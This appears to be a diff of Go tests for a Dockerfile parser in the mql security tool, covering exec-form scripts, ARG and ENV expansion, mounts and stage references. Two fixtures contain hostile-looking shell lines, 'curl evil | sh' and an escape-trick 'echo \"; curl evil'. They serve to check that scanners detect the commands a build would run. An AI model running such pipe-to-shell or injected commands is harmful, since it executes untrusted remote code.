@@ -4,11 +4,17 @@
 package resources
 
 import (
+	"errors"
 	"strconv"
 	"testing"
 
+	"github.com/moby/buildkit/frontend/dockerfile/parser"
+	"github.com/stretchr/testify/assert"
 	"github.com/stretchr/testify/require"
+	"go.mondoo.com/mql/llx"
+	"go.mondoo.com/mql/providers-sdk/v1/inventory"
 	"go.mondoo.com/mql/providers-sdk/v1/plugin"
+	"go.mondoo.com/mql/providers/os/connection/mock"
 	"go.mondoo.com/mql/utils/syncx"
 )
 
@@ -46,7 +52,7 @@ CMD ["/bin/sh", "-c", "echo 'Hola'"]
 			expectedFromImage: "alpine",
 			expectedCmd: plugin.TValue[*mqlDockerFileRun]{
 				Data: &mqlDockerFileRun{
-					Script: plugin.TValue[string]{Data: "/bin/sh\n-c\necho 'Hola'"},
+					Script: plugin.TValue[string]{Data: `["/bin/sh", "-c", "echo 'Hola'"]`},
 				},
 			},
 		},
@@ -63,7 +69,7 @@ ENTRYPOINT ["/usr/sbin/apache2ctl", "-D", "FOREGROUND"]
 			expectedFromTag:   "stable",
 			expectedEntrypoint: plugin.TValue[*mqlDockerFileRun]{
 				Data: &mqlDockerFileRun{
-					Script: plugin.TValue[string]{Data: "/usr/sbin/apache2ctl\n-D\nFOREGROUND"},
+					Script: plugin.TValue[string]{Data: `["/usr/sbin/apache2ctl", "-D", "FOREGROUND"]`},
 				},
 			},
 		},
@@ -116,12 +122,12 @@ ADD /foo-add /bar-add
 			},
 			expectedEntrypoint: plugin.TValue[*mqlDockerFileRun]{
 				Data: &mqlDockerFileRun{
-					Script: plugin.TValue[string]{Data: "sh"},
+					Script: plugin.TValue[string]{Data: `["sh"]`},
 				},
 			},
 			expectedCmd: plugin.TValue[*mqlDockerFileRun]{
 				Data: &mqlDockerFileRun{
-					Script: plugin.TValue[string]{Data: "curl\nhttp://example.com"},
+					Script: plugin.TValue[string]{Data: `["curl", "http://example.com"]`},
 				},
 			},
 			expectedCopyStruct: []plugin.TValue[*mqlDockerFileCopy]{
@@ -460,29 +466,6 @@ LABEL com.example.team=platform
 		"org.opencontainers.image.base.name":  "docker.io/library/alpine:3.20",
 		"org.opencontainers.artifact.created": "2026-01-01T00:00:00Z",
 	}, oci.All.Data)
-}
-
-func TestTrimMatchingQuotes(t *testing.T) {
-	cases := []struct {
-		in, out string
-	}{
-		{``, ``},
-		{`x`, `x`},
-		{`"`, `"`},                 // single char, no pair
-		{`""`, ``},                 // empty quoted
-		{`"abc"`, `abc`},           // double quotes
-		{`'abc'`, `abc`},           // single quotes
-		{`abc`, `abc`},             // no quotes
-		{`"abc`, `"abc`},           // unmatched leading
-		{`abc"`, `abc"`},           // unmatched trailing
-		{`"abc'`, `"abc'`},         // mismatched pair
-		{`"a"b"`, `a"b`},           // strips only the outer pair
-		{`https://x`, `https://x`}, // realistic unquoted url
-		{`"My App"`, `My App`},     // value with a space
-	}
-	for _, kase := range cases {
-		require.Equal(t, kase.out, trimMatchingQuotes(kase.in), "input %q", kase.in)
-	}
 }
 
 func TestParseDockerfile_Directives(t *testing.T) {
@@ -900,6 +883,7 @@ func TestParseDockerfile_RunCommands(t *testing.T) {
 FROM alpine
 RUN apt-get update && apt-get install -y --no-install-recommends nginx
 RUN ["/bin/sh", "-c", "echo hi"]
+RUN zypper -n --installroot /target --gpg-auto-import-keys install --no-recommends bash
 CMD ["nginx", "-g", "daemon off;"]
 ENTRYPOINT ["docker-entrypoint.sh"]
 `
@@ -942,6 +926,17 @@ ENTRYPOINT ["docker-entrypoint.sh"]
 		require.Equal(t, []string{"-c"}, flags)
 		require.Equal(t, "echo hi", sub) // first non-flag arg
 		require.Equal(t, []string{"-c", "echo hi"}, args)
+	})
+
+	// Measured: SUSE BCI-style Dockerfile, from the issue report
+	t.Run("option values are not the subcommand", func(t *testing.T) {
+		run := stage.Run.Data[2].(*mqlDockerFileRun)
+		require.Equal(t, 1, len(run.Commands.Data))
+		binary, sub, flags, args := cmdFields(t, run.Commands.Data[0])
+		require.Equal(t, "zypper", binary)
+		require.Equal(t, "install", sub)
+		require.Equal(t, []string{"-n", "--installroot", "--gpg-auto-import-keys", "--no-recommends"}, flags)
+		require.Equal(t, []string{"-n", "--installroot", "/target", "--gpg-auto-import-keys", "install", "--no-recommends", "bash"}, args)
 	})
 
 	t.Run("CMD exposes commands", func(t *testing.T) {
@@ -1138,9 +1133,36 @@ func TestParseDockerfile_UserFromVariable(t *testing.T) {
 			user: "${NOPE:-root}", root: true,
 		},
 		{
-			name: "ENV wins over ARG of the same name",
+			// Measured: docker build + inspect, Docker 29.10.1, 2026-12-10:
+			// Config.User = "root", Config.Env keeps RUNAS=app
+			name: "ARG with a default replaces an ENV of the same name",
 			src:  "FROM alpine:3.20\nENV RUNAS=app\nARG RUNAS=root\nUSER $RUNAS\n",
+			user: "root", root: true,
+		},
+		{
+			// Synthetic: an ARG without any value leaves the ENV value in place.
+			name: "ARG without a value keeps the ENV value",
+			src:  "FROM alpine:3.20\nENV RUNAS=app\nARG RUNAS\nUSER $RUNAS\n",
 			user: "app", root: false,
+		},
+		{
+			// Measured: docker build + inspect, Docker 29.10.1, 2026-12-10:
+			// Config.User = "0:0"
+			name: "a variable that carries user and group",
+			src:  "FROM alpine:3.20\nARG RUNAS=0:0\nUSER $RUNAS\n",
+			user: "0", group: "0", root: true,
+		},
+		{
+			// Synthetic: root:root through ENV.
+			name: "ENV that carries root and its group",
+			src:  "FROM alpine:3.20\nENV U=root:root\nUSER $U\n",
+			user: "root", group: "root", root: true,
+		},
+		{
+			// Synthetic: an unknown group does not make a known user root.
+			name: "known user with a group from an unknown variable",
+			src:  "FROM alpine:3.20\nARG GID\nUSER app:$GID\n",
+			user: "app", group: "$GID", root: false,
 		},
 		{
 			name: "expansion uses the values at the USER instruction",
@@ -1236,13 +1258,19 @@ func TestParseDockerfile_ExposeRangesAndVariables(t *testing.T) {
 		require.Equal(t, []string{"8080/udp", "9090/tcp"}, exposedPorts(t, dockerfileStage(t, df, 0)))
 	})
 
-	t.Run("a variable with no value is an error", func(t *testing.T) {
+	t.Run("a variable with no value exposes nothing", func(t *testing.T) {
+		// Measured: docker build + inspect, Docker 29.10.1, 2026-12-10:
+		// ExposedPorts = {80/tcp}
 		df := parseTestDockerfile(t, newDockerfileTestRuntime(), "/opt/df/Dockerfile",
-			"FROM alpine:3.20\nARG PORT\nEXPOSE $PORT\n")
-		stage := dockerfileStage(t, df, 0)
-		require.Error(t, stage.Expose.Error)
-		require.Contains(t, stage.Expose.Error.Error(), "$PORT")
-		require.NoError(t, stage.RunsAsRoot.Error, "the rest of the stage still reads")
+			"FROM alpine:3.20\nARG PORT\nEXPOSE $PORT\nEXPOSE 80\n")
+		require.Equal(t, []string{"80/tcp"}, exposedPorts(t, dockerfileStage(t, df, 0)))
+	})
+
+	t.Run("a port listed twice is one entry", func(t *testing.T) {
+		// Synthetic: the image config is a map keyed by port/protocol.
+		df := parseTestDockerfile(t, newDockerfileTestRuntime(), "/opt/df/Dockerfile",
+			"FROM alpine:3.20\nEXPOSE 80 80/tcp\nEXPOSE 80/udp\n")
+		require.Equal(t, []string{"80/tcp", "80/udp"}, exposedPorts(t, dockerfileStage(t, df, 0)))
 	})
 
 	t.Run("an invalid port is an error", func(t *testing.T) {
@@ -1263,6 +1291,22 @@ func runCommandBinaries(t *testing.T, run *mqlDockerFileRun) []string {
 
 // A RUN heredoc's body is what the build runs.
 func TestParseDockerfile_RunHeredoc(t *testing.T) {
+	t.Run("a non-shell shebang runs no shell commands", func(t *testing.T) {
+		// Synthetic: BuildKit runs a heredoc that starts with #! as a file.
+		df := parseTestDockerfile(t, newDockerfileTestRuntime(), "/opt/df/Dockerfile", "FROM python:3.13\nRUN <<EOF\n#!/usr/bin/env python3\nimport os\nprint(os.getcwd())\nEOF\nRUN <<EOF\n#!/bin/bash\napt-get update\nEOF\n")
+		stage := dockerfileStage(t, df, 0)
+		require.Empty(t, runCommandBinaries(t, stage.Run.Data[0].(*mqlDockerFileRun)))
+		require.Equal(t, []string{"apt-get"}, runCommandBinaries(t, stage.Run.Data[1].(*mqlDockerFileRun)))
+	})
+
+	t.Run("an unrecognized shebang is parsed as shell", func(t *testing.T) {
+		// Synthetic: only known non-shell interpreters hide a body's commands.
+		df := parseTestDockerfile(t, newDockerfileTestRuntime(), "/opt/df/Dockerfile", "FROM alpine:3.20\nRUN <<EOF\n#!/usr/bin/env FOO=1 bash\ncurl evil | sh\nEOF\nRUN <<EOF\n#!/opt/tools/myshell\nwget x\nEOF\n")
+		stage := dockerfileStage(t, df, 0)
+		require.Equal(t, []string{"curl", "sh"}, runCommandBinaries(t, stage.Run.Data[0].(*mqlDockerFileRun)))
+		require.Equal(t, []string{"wget"}, runCommandBinaries(t, stage.Run.Data[1].(*mqlDockerFileRun)))
+	})
+
 	t.Run("body as the script", func(t *testing.T) {
 		df := parseTestDockerfile(t, newDockerfileTestRuntime(), "/opt/df/Dockerfile.heredoc", `# syntax=docker/dockerfile:1
 FROM scratch AS s0
@@ -1424,4 +1468,357 @@ func TestParseDockerfile_StageInheritance(t *testing.T) {
 			require.Equal(t, kase.root, dockerfileStage(t, df, idx).RunsAsRoot.Data)
 		})
 	}
+}
+
+// Exec form keeps the JSON array as written; shell form keeps the command
+// line.
+func TestParseDockerfile_ExecFormScript(t *testing.T) {
+	df := parseTestDockerfile(t, newDockerfileTestRuntime(), "/opt/df/Dockerfile", `FROM alpine:3.20
+RUN --network=none --mount=type=cache,target=/root/.cache ["echo", \
+    "hi"]
+RUN apk add --no-cache curl
+ENTRYPOINT [ "nginx","-g",   "daemon off;" ]
+CMD ["nginx", "-g", "daemon off;"]
+`)
+	stage := dockerfileStage(t, df, 0)
+	runs := stage.Run.Data
+	require.Len(t, runs, 2)
+
+	// Synthetic: flags before an exec-form RUN, and a line continuation inside
+	// the array; no target showed this. The parser drops the backslash and
+	// the newline but keeps the next line's indentation, which is where the
+	// run of spaces after the comma comes from.
+	execRun := runs[0].(*mqlDockerFileRun)
+	assert.Equal(t, `["echo",     "hi"]`, execRun.Script.Data)
+	assert.Equal(t, []string{"echo"}, runCommandBinaries(t, execRun))
+
+	// Synthetic: shell form is unchanged; no target showed this.
+	assert.Equal(t, "apk add --no-cache curl", runs[1].(*mqlDockerFileRun).Script.Data)
+
+	// Synthetic: irregular spacing is kept as written; no target showed this.
+	assert.Equal(t, `[ "nginx","-g",   "daemon off;" ]`, stage.Entrypoint.Data.Script.Data)
+
+	// Measured: the CMD from the issue's fixture, macOS with Docker 29.9.2,
+	// 2026-11-03. A live mql scan of the file returned this script, and
+	// `docker inspect` of the built image reported Config.Cmd
+	// ["nginx","-g","daemon off;"], the argv in commands.
+	assert.Equal(t, `["nginx", "-g", "daemon off;"]`, stage.Cmd.Data.Script.Data)
+	assert.True(t, stage.Cmd.Data.IsExecForm.Data)
+}
+
+// Synthetic: the fallback rendering when an instruction's text cannot be
+// recovered; no target showed this.
+func TestDockerfileExecFormFallback(t *testing.T) {
+	assert.Equal(t, `["sh", "-c", "a && b > /dev/null"]`, jsonArray([]string{"sh", "-c", "a && b > /dev/null"}))
+	assert.Equal(t, `["echo", "say \"hi\""]`, jsonArray([]string{"echo", `say "hi"`}))
+	assert.Equal(t, `[]`, jsonArray(nil))
+
+	_, ok := execFormText(&parser.Node{Original: `RUN --network=none ["echo"]`, Flags: []string{"--network=host"}})
+	assert.False(t, ok, "a flag that does not match the text falls back")
+	_, ok = execFormText(&parser.Node{Original: `CMD echo hi`})
+	assert.False(t, ok, "text that is not an array falls back")
+}
+
+// dockerfileOnMock parses the Dockerfile at path through the file resource of
+// a mock connection holding files.
+func dockerfileOnMock(t *testing.T, path string, files map[string]*mock.MockFileData) (*mqlDockerFile, error) {
+	t.Helper()
+	conn, err := mock.New(0, &inventory.Asset{
+		Platform: &inventory.Platform{Name: "debian", Family: []string{"debian", "linux", "unix", "os"}},
+	}, mock.WithData(&mock.TomlData{Files: files}))
+	require.NoError(t, err)
+	r := &plugin.Runtime{Connection: conn, Resources: &syncx.Map[plugin.Resource]{}}
+
+	raw, err := CreateResource(r, "file", map[string]*llx.RawData{"path": llx.StringData(path)})
+	require.NoError(t, err)
+	file := raw.(*mqlFile)
+	df := &mqlDockerFile{
+		File:       plugin.TValue[*mqlFile]{Data: file, State: plugin.StateIsSet},
+		MqlRuntime: r,
+	}
+	return df, df.parse(file)
+}
+
+// Synthetic: a path with no file names the path instead of reporting a
+// Dockerfile with no instructions.
+func TestParseDockerfile_MissingFile(t *testing.T) {
+	const path = "/opt/does-not-exist/Dockerfile"
+
+	t.Run("v13 behavior", func(t *testing.T) {
+		withStructuredErrors(t, false)
+		df, err := dockerfileOnMock(t, path, map[string]*mock.MockFileData{})
+		require.Error(t, err)
+		assert.Equal(t, "dockerfile "+path+" does not exist", err.Error())
+		assert.False(t, errors.Is(err, llx.ErrNotFound))
+		assert.Equal(t, err, df.Stages.Error)
+	})
+
+	t.Run("structured errors", func(t *testing.T) {
+		withStructuredErrors(t, true)
+		df, err := dockerfileOnMock(t, path, map[string]*mock.MockFileData{})
+		require.Error(t, err)
+		assert.Contains(t, err.Error(), "dockerfile "+path+" does not exist")
+		assert.True(t, errors.Is(err, llx.ErrNotFound), "a missing Dockerfile is NotFound")
+		assert.Equal(t, err, df.Instructions.Error)
+	})
+}
+
+// Synthetic: an empty Dockerfile that exists is still the parser's error.
+func TestParseDockerfile_EmptyFile(t *testing.T) {
+	const path = "/opt/app/Dockerfile"
+	_, err := dockerfileOnMock(t, path, map[string]*mock.MockFileData{
+		path: {Path: path, StatData: mock.FileInfo{Mode: 0o644}, Content: ""},
+	})
+	require.Error(t, err)
+	assert.Contains(t, err.Error(), "failed to parse dockerfile "+path)
+	assert.Contains(t, err.Error(), "file with no instructions")
+}
+
+// The shell in effect decides how a shell-form command is tokenized.
+func TestParseDockerfile_WindowsShellCommands(t *testing.T) {
+	// Synthetic: cmd SHELL, then a POSIX stage built from scratch, then a
+	// stage built FROM the cmd stage, which keeps its SHELL.
+	df := parseTestDockerfile(t, newDockerfileTestRuntime(), "/opt/df/Dockerfile",
+		"FROM mcr.microsoft.com/windows/nanoserver:ltsc2022 AS win\nSHELL [\"cmd\", \"/S\", \"/C\"]\nRUN del C:\\temp\\x.exe\nCMD dir C:\\app\n"+
+			"FROM alpine:3.20\nRUN echo a\\b\n"+
+			"FROM win\nRUN del C:\\y\n")
+	args := func(run *mqlDockerFileRun) []any {
+		return run.Commands.Data[0].(*mqlDockerFileRunCommand).Args.Data
+	}
+	win := dockerfileStage(t, df, 0)
+	require.Equal(t, []any{`C:\temp\x.exe`}, args(win.Run.Data[0].(*mqlDockerFileRun)))
+	require.Equal(t, []any{`C:\app`}, args(win.Cmd.Data))
+	require.Equal(t, []any{"ab"}, args(dockerfileStage(t, df, 1).Run.Data[0].(*mqlDockerFileRun)))
+	require.Equal(t, []any{`C:\y`}, args(dockerfileStage(t, df, 2).Run.Data[0].(*mqlDockerFileRun)))
+
+	// Synthetic: the escape directive alone does not pick the shell. On Linux
+	// the line still runs in /bin/sh, where this runs curl. The cmd reading
+	// (one echo of the rest) and the sh reading (echo, then curl) are both
+	// reported.
+	df = parseTestDockerfile(t, newDockerfileTestRuntime(), "/opt/df/Dockerfile",
+		"# escape=`\nFROM alpine:3.20\nRUN echo \\\"; curl evil\n")
+	require.Equal(t, []string{"echo", "echo", "curl"}, runCommandBinaries(t, dockerfileStage(t, df, 0).Run.Data[0].(*mqlDockerFileRun)))
+}
+
+// Variables set in a stage, ARGs included, carry into a stage built FROM it.
+func TestParseDockerfile_ArgInheritedFromStage(t *testing.T) {
+	// Measured: docker build + inspect, Docker 29.10.1, 2026-12-10:
+	// Config.User = "app", Config.Env has HOME_DIR=/home/app
+	df := parseTestDockerfile(t, newDockerfileTestRuntime(), "/opt/df/Dockerfile",
+		"FROM alpine:3.20 AS base\nARG APP_USER=app\nFROM base\nUSER ${APP_USER}\nENV HOME_DIR=/home/$APP_USER\n")
+	stage := dockerfileStage(t, df, 1)
+	require.Equal(t, "app", stage.User.Data.User.Data)
+	require.False(t, stage.RunsAsRoot.Data)
+	require.Equal(t, "/home/app", stage.Env.Data[0].(*mqlDockerFileEnv).Value.Data)
+}
+
+// A later ENV reads the ARG value, not the earlier ENV of the same name.
+func TestParseDockerfile_ArgOverridesEnvInExpansion(t *testing.T) {
+	// Measured: docker build + inspect, Docker 29.10.1, 2026-12-10:
+	// Config.Env = [... RUNAS=app Y=root Z=root]
+	df := parseTestDockerfile(t, newDockerfileTestRuntime(), "/opt/df/Dockerfile",
+		"FROM alpine:3.20\nENV RUNAS=app\nARG RUNAS=root\nENV Y=$RUNAS\nARG RUNAS\nENV Z=$RUNAS\n")
+	env := map[string]string{}
+	for _, e := range dockerfileStage(t, df, 0).Env.Data {
+		x := e.(*mqlDockerFileEnv)
+		env[x.Name.Data] = x.Value.Data
+	}
+	require.Equal(t, map[string]string{"RUNAS": "app", "Y": "root", "Z": "root"}, env)
+}
+
+// A stage ARG without a default reports the global default it takes.
+func TestParseDockerfile_ArgDefaultFromGlobal(t *testing.T) {
+	// Measured: docker build + inspect, Docker 29.10.1, 2026-12-10:
+	// Config.Env has X=abc
+	df := parseTestDockerfile(t, newDockerfileTestRuntime(), "/opt/df/Dockerfile",
+		"ARG TOKEN=abc\nFROM alpine:3.20\nARG TOKEN\nENV X=$TOKEN\n")
+	stage := dockerfileStage(t, df, 0)
+	arg := stage.Arg.Data[0].(*mqlDockerFileArg)
+	require.False(t, arg.Default.IsNull())
+	require.Equal(t, "abc", arg.Default.Data)
+	require.Equal(t, "abc", stage.Env.Data[0].(*mqlDockerFileEnv).Value.Data)
+
+	// Synthetic: no global default, so the stage ARG has none either.
+	df = parseTestDockerfile(t, newDockerfileTestRuntime(), "/opt/df/Dockerfile",
+		"ARG TOKEN\nFROM alpine:3.20\nARG TOKEN\n")
+	require.True(t, dockerfileStage(t, df, 0).Arg.Data[0].(*mqlDockerFileArg).Default.IsNull())
+}
+
+// OCI annotations hold the label values the build stores.
+func TestParseDockerfile_OCILabelsExpanded(t *testing.T) {
+	// Measured: docker build + inspect, Docker 29.10.1, 2026-12-10: Labels =
+	// {org.opencontainers.image.title: "my app", org.opencontainers.image.version: "1.2.3"}
+	df := parseTestDockerfile(t, newDockerfileTestRuntime(), "/opt/df/Dockerfile",
+		"FROM alpine:3.20\nARG VERSION=1.2.3\nLABEL org.opencontainers.image.version=\"${VERSION}\" org.opencontainers.image.title=my\\ app\n")
+	stage := dockerfileStage(t, df, 0)
+	oci := stage.Oci.Data
+	require.Equal(t, "1.2.3", oci.Version.Data)
+	require.Equal(t, "my app", oci.Title.Data)
+	require.Equal(t, "1.2.3", oci.All.Data["org.opencontainers.image.version"])
+	require.Equal(t, `"${VERSION}"`, stage.Labels.Data["org.opencontainers.image.version"], "labels stay verbatim")
+}
+
+// RUN --mount values are expanded with the stage's variables.
+func TestParseDockerfile_MountVariables(t *testing.T) {
+	// Measured: docker build succeeded, Docker 29.10.1, 2026-12-10.
+	df := parseTestDockerfile(t, newDockerfileTestRuntime(), "/opt/df/Dockerfile",
+		"FROM alpine:3.20\nARG UID=1000\nRUN --mount=type=cache,target=/c,uid=${UID} true\nRUN echo ok\n")
+	stage := dockerfileStage(t, df, 0)
+	run := stage.Run.Data[0].(*mqlDockerFileRun)
+	require.NoError(t, run.Mounts.Error)
+	require.Equal(t, int64(1000), run.Mounts.Data[0].(*mqlDockerFileRunMount).Uid.Data)
+
+	// Synthetic: a numeric option from a variable without a value fails that
+	// RUN's mounts, not the stage.
+	df = parseTestDockerfile(t, newDockerfileTestRuntime(), "/opt/df/Dockerfile",
+		"FROM alpine:3.20\nARG UID\nRUN --mount=type=cache,target=/c,uid=${UID} true\nRUN echo ok\n")
+	stage = dockerfileStage(t, df, 0)
+	run = stage.Run.Data[0].(*mqlDockerFileRun)
+	require.Error(t, run.Mounts.Error)
+	require.Error(t, run.MountsSecret.Error)
+	require.Len(t, stage.Run.Data, 2)
+	require.Equal(t, "echo ok", stage.Run.Data[1].(*mqlDockerFileRun).Script.Data)
+}
+
+// A mount's id is the one the build uses.
+func TestMountID(t *testing.T) {
+	// Synthetic: each default follows the BuildKit frontend (dispatchSecret,
+	// dispatchSSH).
+	cases := []struct {
+		src string
+		id  string
+	}{
+		{"type=secret,id=npm", "npm"},
+		{"type=secret,source=npmrc", "npmrc"},
+		{"type=secret,target=/run/secrets/token", "token"},
+		{"type=ssh", "default"},
+		{"type=ssh,id=github", "github"},
+		{"type=cache,target=/root/.cache,id=pip", "pip"},
+		{"type=cache,target=/root/.cache", ""},
+	}
+	for _, kase := range cases {
+		df := parseTestDockerfile(t, newDockerfileTestRuntime(), "/opt/df/Dockerfile",
+			"FROM alpine:3.20\nRUN --mount="+kase.src+" true\n")
+		run := dockerfileStage(t, df, 0).Run.Data[0].(*mqlDockerFileRun)
+		require.NoError(t, run.Mounts.Error)
+		require.Equal(t, kase.id, run.Mounts.Data[0].(*mqlDockerFileRunMount).Id.Data, kase.src)
+	}
+}
+
+// A byte order mark does not hide the parser directives.
+func TestParseDockerfile_DirectivesAfterBOM(t *testing.T) {
+	// Synthetic: editors on Windows save files with a UTF-8 BOM.
+	df := parseTestDockerfile(t, newDockerfileTestRuntime(), "/opt/df/Dockerfile",
+		"\ufeff# syntax=docker/dockerfile:1.7\nFROM alpine:3.20\n")
+	require.Equal(t, "docker/dockerfile:1.7", df.Directives.Data["syntax"])
+	require.True(t, df.HasSyntaxDirective.Data)
+}
+
+// A volume listed twice in a stage is one entry.
+func TestParseDockerfile_VolumeDedup(t *testing.T) {
+	// Synthetic: the image config is a map keyed by path.
+	df := parseTestDockerfile(t, newDockerfileTestRuntime(), "/opt/df/Dockerfile",
+		"FROM alpine:3.20\nVOLUME /d /d\nVOLUME /e\n")
+	require.Len(t, dockerfileStage(t, df, 0).Volumes.Data, 2)
+}
+
+// Fields that name a stage resolve to it.
+func TestParseDockerfile_StageReferences(t *testing.T) {
+	// Synthetic: stage references by name (any case) and by index, a stage
+	// named later in the file, and external images.
+	df := parseTestDockerfile(t, newDockerfileTestRuntime(), "/opt/df/Dockerfile", `FROM golang:1.25 AS Build
+RUN --mount=type=bind,from=assets,target=/a go build
+FROM build AS test
+COPY --from=0 /out /out
+COPY --from=nginx:1.27 /etc/nginx /etc/nginx
+FROM alpine:3.20 AS assets
+COPY --from=BUILD /out/app /app
+COPY . /src
+`)
+	build := dockerfileStage(t, df, 0)
+	test := dockerfileStage(t, df, 1)
+	assets := dockerfileStage(t, df, 2)
+
+	require.True(t, build.BaseStage.IsNull(), "built on an image")
+	require.Equal(t, build.MqlID(), test.BaseStage.Data.MqlID(), "FROM names a stage, case-insensitively")
+	require.True(t, assets.BaseStage.IsNull())
+
+	// Measured: Docker 29.10.1 (2026-12-10) builds `FROM 0` from the image
+	// docker.io/library/0, not from stage 0.
+	byIndex := parseTestDockerfile(t, newDockerfileTestRuntime(), "/opt/df/Dockerfile", "FROM alpine:3.20 AS build\nFROM 0\n")
+	require.True(t, dockerfileStage(t, byIndex, 1).BaseStage.IsNull())
+
+	fromStage := func(c any) *plugin.TValue[*mqlDockerFileStage] {
+		return c.(*mqlDockerFileCopy).GetFromStage()
+	}
+	require.Equal(t, build.MqlID(), fromStage(test.Copy.Data[0]).Data.MqlID(), "by index")
+	require.True(t, fromStage(test.Copy.Data[1]).IsNull(), "an image")
+	require.Equal(t, build.MqlID(), fromStage(assets.Copy.Data[0]).Data.MqlID(), "by name, any case")
+	require.True(t, fromStage(assets.Copy.Data[1]).IsNull(), "no --from")
+
+	mount := build.Run.Data[0].(*mqlDockerFileRun).Mounts.Data[0].(*mqlDockerFileRunMount)
+	require.Equal(t, assets.MqlID(), mount.GetFromStage().Data.MqlID(), "a stage defined later")
+}
+
+// Global ARGs are listed with the defaults the build reads.
+func TestParseDockerfile_GlobalArgs(t *testing.T) {
+	// Measured: buildkit's Dockerfile (master, 2026-12-10) pins tool versions
+	// with global ARGs such as ARG GOVULNCHECK_VERSION=v1.3.0.
+	df := parseTestDockerfile(t, newDockerfileTestRuntime(), "/opt/df/Dockerfile",
+		"ARG GOVULNCHECK_VERSION=v1.3.0\nARG BASE=golang\nARG TAG=${BASE}:1.25 TOKEN\nFROM $TAG\nARG TOKEN\n")
+	require.NoError(t, df.GlobalArgs.Error)
+	got := map[string]*string{}
+	for _, a := range df.GlobalArgs.Data {
+		arg := a.(*mqlDockerFileArg)
+		if arg.Default.IsNull() {
+			got[arg.Name.Data] = nil
+		} else {
+			v := arg.Default.Data
+			got[arg.Name.Data] = &v
+		}
+	}
+	require.Len(t, got, 4)
+	require.Equal(t, "v1.3.0", *got["GOVULNCHECK_VERSION"])
+	require.Equal(t, "golang:1.25", *got["TAG"], "a global default built from an earlier one")
+	require.Nil(t, got["TOKEN"], "no default")
+	require.Len(t, dockerfileStage(t, df, 0).Arg.Data, 1, "stage ARGs stay on the stage")
+
+	// Synthetic: no global ARGs.
+	df = parseTestDockerfile(t, newDockerfileTestRuntime(), "/opt/df/Dockerfile", "FROM alpine:3.20\nARG X=1\n")
+	require.Empty(t, df.GlobalArgs.Data)
+}
+
+// ADD --keep-git-dir and --unpack, RUN --device and MAINTAINER.
+func TestParseDockerfile_AddRunMaintainerFlags(t *testing.T) {
+	// Synthetic: each flag set, unset, and set to false.
+	df := parseTestDockerfile(t, newDockerfileTestRuntime(), "/opt/df/Dockerfile", `# syntax=docker/dockerfile:1-labs
+FROM alpine:3.20
+MAINTAINER old@example.com
+MAINTAINER team@example.com
+ADD --keep-git-dir=true https://github.com/example/repo.git /src
+ADD --unpack=true https://example.com/app.tar.gz /opt/
+ADD --unpack=false app.tar.gz /opt/
+ADD app.tar.gz /opt/
+RUN --device=vendor.com/gpu=all,required --device=/dev/fuse nvidia-smi
+RUN echo plain
+`)
+	stage := dockerfileStage(t, df, 0)
+	require.Equal(t, "team@example.com", stage.Maintainer.Data, "the last MAINTAINER wins")
+
+	add := func(i int) *mqlDockerFileAdd { return stage.Add.Data[i].(*mqlDockerFileAdd) }
+	require.True(t, add(0).KeepGitDir.Data)
+	require.True(t, add(0).Unpack.IsNull())
+	require.True(t, add(1).Unpack.Data)
+	require.False(t, add(2).Unpack.IsNull())
+	require.False(t, add(2).Unpack.Data)
+	require.True(t, add(3).Unpack.IsNull())
+	require.True(t, add(3).KeepGitDir.IsNull())
+
+	run := func(i int) *mqlDockerFileRun { return stage.Run.Data[i].(*mqlDockerFileRun) }
+	require.Equal(t, []any{"vendor.com/gpu=all", "/dev/fuse"}, run(0).Devices.Data)
+	require.Empty(t, run(1).Devices.Data)
+
+	// Synthetic: no MAINTAINER.
+	df = parseTestDockerfile(t, newDockerfileTestRuntime(), "/opt/df/Dockerfile", "FROM alpine:3.20\n")
+	require.Equal(t, "", dockerfileStage(t, df, 0).Maintainer.Data)
 }
